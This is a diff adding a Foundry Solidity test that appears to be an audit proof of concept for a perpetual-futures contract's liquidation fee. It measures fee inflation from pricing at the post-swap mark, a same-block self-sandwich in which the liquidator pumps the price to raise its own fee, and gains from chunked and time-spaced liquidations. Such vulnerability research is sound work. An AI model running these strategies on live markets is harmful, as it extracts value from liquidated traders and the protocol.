@@ -1,0 +1,342 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import {FixedPointMathLib} from "@solady/src/utils/FixedPointMathLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+/// @dev quantifies the "liq fee priced at the liquidator's own post-swap mark" claim
+contract LiqFeeMarkBias is Base {
+    using SafeTransferLib for address;
+    using FixedPointMathLib for *;
+
+    Perp public perp;
+    address public LP = makeAddr("LP");
+    address public VICTIM_S = makeAddr("VICTIM_S");
+    address public VICTIM_L = makeAddr("VICTIM_L");
+    address public PUSHER = makeAddr("PUSHER");
+    address public LIQ = makeAddr("LIQ");
+
+    uint256 emaSlot;
+    uint128 public LP_LIQ = 200_000_000_000;
+    int256 public PUSH = 1400e6;
+    int256 public PUSH_L = 2400e6;
+    int128 public VSIZE = 100e6;
+    uint128 public VMARGIN = 600e6;
+    uint256 public WARP_BEFORE_LIQ = 40 minutes;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        emaSlot = findEmaSlot();
+        vm.warp(1_000_000);
+    }
+
+    function findEmaSlot() internal view returns (uint256) {
+        bytes32 want = bytes32((INITIAL_INDEX << 128) | INITIAL_INDEX);
+        for (uint256 i; i < 40; ++i) {
+            if (vm.load(address(perp), bytes32(i)) == want) return i;
+        }
+        revert("ema slot not found");
+    }
+
+    function emas() internal view returns (uint256 emaAmm, uint256 emaIdx) {
+        uint256 w = uint256(vm.load(address(perp), bytes32(emaSlot)));
+        emaAmm = uint128(w);
+        emaIdx = uint128(w >> 128);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, USDC.balanceOf(who) + amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), type(uint256).max);
+    }
+
+    function spotX96() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+    }
+
+    /// @dev live mark using CURRENT stored emas (i.e. what a call at dt=0 would price at)
+    function markNow() internal view returns (uint256) {
+        (uint256 ea, uint256 ei) = emas();
+        return PRICING.fairPrice(spotX96(), identityBeacon.index(), ea, ei);
+    }
+
+    /// @dev the mark liquidateTaker gates eligibility on: emas advanced with the PRE-swap spot
+    function markPreSwap() internal view returns (uint256) {
+        (uint256 ea, uint256 ei) = emas();
+        uint256 dt = block.timestamp - uint256(perp.rates().lastTouch);
+        uint256 sp = spotX96();
+        uint256 idx = identityBeacon.index();
+        if (dt != 0) {
+            uint256 alpha = uint256((-int256(dt.divWad(EMA_WINDOW))).expWad());
+            ea = (ea * alpha + sp * (WAD - alpha)) / WAD;
+            ei = (ei * alpha + idx * (WAD - alpha)) / WAD;
+        }
+        return PRICING.fairPrice(sp, idx, ea, ei);
+    }
+
+    function usd(uint256 x96) internal pure returns (uint256) {
+        return x96 * 1e6 / Q96;
+    }
+
+    function openDepth() internal {
+        fund(LP, 5_000_000e6);
+        vm.prank(LP);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: LP,
+                margin: 2_500_000e6,
+                tickLower: 30000, // ~$20
+                tickUpper: 48000, // ~$121
+                liquidity: LP_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+    }
+
+    /// push the amm price with a taker position held by PUSHER, letting the ema catch up
+    function pushPrice(int256 perpDelta, uint256 steps) internal returns (uint256 posId) {
+        fund(PUSHER, 5_000_000e6);
+        vm.prank(PUSHER);
+        posId = perp.openTaker(
+            OpenTakerParams({
+                holder: PUSHER,
+                margin: 1_000_000e6,
+                perpDelta: perpDelta / int256(steps),
+                amt1Limit: perpDelta > 0 ? MAX_AMT1_IN : MIN_AMT1_OUT
+            })
+        );
+        uint256 ts = block.timestamp;
+        for (uint256 i = 1; i < steps; ++i) {
+            ts += 40 minutes;
+            vm.warp(ts);
+            vm.prank(PUSHER);
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: posId,
+                    marginDelta: 0,
+                    perpDelta: perpDelta / int256(steps),
+                    amt1Limit: perpDelta > 0 ? MAX_AMT1_IN : MIN_AMT1_OUT
+                })
+            );
+        }
+        ts += 40 minutes;
+        vm.warp(ts);
+        console2.log("push done ts", ts);
+    }
+
+    // ---------------------------------------------------------------- SHORT (buy) : fee inflated
+    function test_shortLiquidationFeeInflation() public { _shortRun(); }
+
+    function test_shortThinPool() public {
+        LP_LIQ = 20_000_000_000;
+        PUSH = 140e6;
+        _shortRun();
+    }
+
+    /// attacker deliberately pumps the amm in the same block to inflate its own liq fee, then unwinds
+    function test_selfSandwichToInflateFee() public {
+        LP_LIQ = 20_000_000_000;
+        PUSH = 140e6;
+        openDepth();
+        fund(VICTIM_S, 100_000e6);
+        vm.prank(VICTIM_S);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM_S, margin: VMARGIN, perpDelta: -int256(VSIZE), amt1Limit: MIN_AMT1_OUT})
+        );
+        pushPrice(PUSH, 6);
+        vm.warp(block.timestamp + WARP_BEFORE_LIQ);
+
+        uint128 size = uint128(uint256(int256(-perp.positions(vp).delta.amount0())));
+        uint256 snapId = vm.snapshotState();
+
+        // ---------- baseline: just liquidate
+        fund(LIQ, 100_000e6);
+        uint256 b0 = USDC.balanceOf(LIQ);
+        vm.prank(LIQ);
+        perp.liquidateTaker(vp, FEE_RECIPIENT, size);
+        uint256 feeBase = USDC.balanceOf(FEE_RECIPIENT);
+        console2.log("baseline liq fee", feeBase);
+        int256 plain = int256(USDC.balanceOf(LIQ)) - int256(b0);
+        console2.log("baseline liquidate-only net (usdc)");
+        console2.logInt(plain);
+
+        // ---------- sandwich: pump, liquidate, unwind (all same block)
+        vm.revertToState(snapId);
+        fund(LIQ, 500_000e6);
+        b0 = USDC.balanceOf(LIQ);
+        console2.log("spot before pump (1e6)", usd(spotX96()));
+        int256 pump = 100e6;
+        vm.prank(LIQ);
+        uint256 ap = perp.openTaker(
+            OpenTakerParams({holder: LIQ, margin: 100_000e6, perpDelta: pump, amt1Limit: MAX_AMT1_IN})
+        );
+        console2.log("spot after pump (1e6)", usd(spotX96()));
+        uint256 fr0 = USDC.balanceOf(FEE_RECIPIENT);
+        vm.prank(LIQ);
+        perp.liquidateTaker(vp, FEE_RECIPIENT, size);
+        console2.log("sandwich liq fee", USDC.balanceOf(FEE_RECIPIENT) - fr0);
+        console2.log("fee uplift from pump", (USDC.balanceOf(FEE_RECIPIENT) - fr0) - feeBase);
+        console2.log("spot after liq  (1e6)", usd(spotX96()));
+        vm.prank(LIQ);
+        perp.adjustTaker(AdjustTakerParams({posId: ap, marginDelta: 0, perpDelta: -pump, amt1Limit: MIN_AMT1_OUT}));
+        int256 sandwich = int256(USDC.balanceOf(LIQ)) - int256(b0);
+        console2.log("sandwich net (usdc)");
+        console2.logInt(sandwich);
+        console2.log("sandwich - baseline");
+        console2.logInt(sandwich - plain);
+    }
+
+    function _shortRun() internal {
+        openDepth();
+
+        // victim short 1000 perps (~$50k notional) at ~12% margin
+        fund(VICTIM_S, 100_000e6);
+        vm.prank(VICTIM_S);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM_S, margin: VMARGIN, perpDelta: -int256(VSIZE), amt1Limit: MIN_AMT1_OUT})
+        );
+
+        // market rallies until the short is liquidatable
+        pushPrice(PUSH, 6);
+
+        {
+            (uint256 ea, uint256 ei) = emas();
+            console2.log("ea (1e6)", usd(ea));
+            console2.log("ei (1e6)", usd(ei));
+            console2.log("index (1e6)", usd(identityBeacon.index()));
+            console2.log("lastTouch", uint256(perp.rates().lastTouch));
+            console2.log("now", block.timestamp);
+            console2.log("markNow (1e6)", usd(markNow()));
+        }
+        console2.log("spot before liq (1e6)", usd(spotX96()));
+        console2.log("markPre  (1e6)", usd(markPreSwap()));
+
+        Position memory p = perp.positions(vp);
+        uint128 size = uint128(uint256(int256(-p.delta.amount0())));
+        console2.log("victim size", size);
+
+        if (WARP_BEFORE_LIQ != 0) vm.warp(block.timestamp + WARP_BEFORE_LIQ);
+        console2.log("dt at liq", block.timestamp - uint256(perp.rates().lastTouch));
+        uint256 markPre = markPreSwap();
+        console2.log("markPre@dt (1e6)", usd(markPre));
+        uint256 before = USDC.balanceOf(LIQ);
+        uint256 g0 = gasleft();
+        vm.prank(LIQ);
+        perp.liquidateTaker(vp, LIQ, size);
+        uint256 gasUsed = g0 - gasleft();
+        uint256 fee = USDC.balanceOf(LIQ) - before;
+
+        uint256 markPost = markNow();
+        console2.log("markPost (1e6)", usd(markPost));
+        console2.log("inflation bps", (markPost * 10000 / markPre) - 10000);
+        console2.log("fee actually paid  ", fee);
+        console2.log("fee at markPre     ", uint256(size).fullMulDiv(markPre, Q96) / 100);
+        console2.log("gas used", gasUsed);
+    }
+
+    // ---------------------------------------------------------------- LONG (sell) : chunking
+    function _setupLong() internal returns (uint256 vp, uint128 size) {
+        openDepth();
+        fund(VICTIM_L, 100_000e6);
+        vm.prank(VICTIM_L);
+        vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM_L, margin: VMARGIN, perpDelta: int256(VSIZE), amt1Limit: MAX_AMT1_IN})
+        );
+        pushPrice(-PUSH_L, 6);
+        size = uint128(uint256(int256(perp.positions(vp).delta.amount0())));
+    }
+
+    function test_longChunkingGain() public {
+        uint256 snapId = vm.snapshotState();
+
+        // ---- one shot
+        (uint256 vp, uint128 size) = _setupLong();
+        console2.log("victim long size", size);
+        if (WARP_BEFORE_LIQ != 0) vm.warp(block.timestamp + WARP_BEFORE_LIQ);
+        console2.log("spot pre (1e6)", usd(spotX96()));
+        console2.log("fundingPerDay before liq (1e18 usd/perp/day)");
+        console2.logInt(int256(perp.rates().fundingPerDay));
+        console2.log("victim long margin now", perp.positions(vp).margin);
+        console2.log("markPre  (1e6)", usd(markPreSwap()));
+        uint256 b0 = USDC.balanceOf(LIQ);
+        uint256 g0 = gasleft();
+        vm.prank(LIQ);
+        perp.liquidateTaker(vp, LIQ, size);
+        uint256 gasOne = g0 - gasleft();
+        uint256 feeOne = USDC.balanceOf(LIQ) - b0;
+        console2.log("markPost one-shot (1e6)", usd(markNow()));
+        console2.log("ONE-SHOT fee", feeOne);
+        console2.log("ONE-SHOT gas", gasOne);
+
+        // ---- chunked, same block
+        vm.revertToState(snapId);
+        (vp, size) = _setupLong();
+        if (WARP_BEFORE_LIQ != 0) vm.warp(block.timestamp + WARP_BEFORE_LIQ);
+        b0 = USDC.balanceOf(LIQ);
+        uint256 n = 20;
+        uint256 gasN;
+        uint256 done;
+        for (uint256 i; i < n; ++i) {
+            uint128 q = i == n - 1 ? size - uint128(done) : size / uint128(n);
+            uint256 g1 = gasleft();
+            vm.prank(LIQ);
+            try perp.liquidateTaker(vp, LIQ, q) {
+                gasN += g1 - gasleft();
+                done += q;
+            } catch (bytes memory err) {
+                console2.log("chunk revert at i", i);
+                console2.logBytes(err);
+                break;
+            }
+        }
+        uint256 feeN = USDC.balanceOf(LIQ) - b0;
+        console2.log("CHUNKED(20, same block) closed", done);
+        console2.log("CHUNKED fee", feeN);
+        console2.log("CHUNKED gas", gasN);
+        // ---- chunked, one chunk per block, spaced > emaWindow (the "ratchet")
+        vm.revertToState(snapId);
+        (vp, size) = _setupLong();
+        uint256 ts = block.timestamp + WARP_BEFORE_LIQ;
+        vm.warp(ts);
+        b0 = USDC.balanceOf(LIQ);
+        uint256 doneR;
+        uint256 gasR;
+        for (uint256 i; i < n; ++i) {
+            uint128 q = i == n - 1 ? size - uint128(doneR) : size / uint128(n);
+            uint256 g2 = gasleft();
+            vm.prank(LIQ);
+            try perp.liquidateTaker(vp, LIQ, q) {
+                gasR += g2 - gasleft();
+                doneR += q;
+            } catch (bytes memory err) {
+                console2.log("ratchet chunk revert at i", i);
+                console2.logBytes(err);
+                break;
+            }
+            ts += 40 minutes;
+            vm.warp(ts);
+        }
+        uint256 feeR = USDC.balanceOf(LIQ) - b0;
+        console2.log("RATCHET(20 blocks, 40min apart) closed", doneR);
+        console2.log("RATCHET fee", feeR);
+        console2.log("RATCHET final mark (1e6)", usd(markNow()));
+        console2.log("RATCHET final spot (1e6)", usd(spotX96()));
+        console2.log("fundingPerDay after (1e18 usd/perp/day)");
+        console2.logInt(int256(perp.rates().fundingPerDay));
+
+        console2.log("gain (chunked - oneshot)");
+        console2.logInt(int256(feeN) - int256(feeOne));
+        console2.log("extra gas");
+        console2.logInt(int256(gasN) - int256(gasOne));
+    }
+}
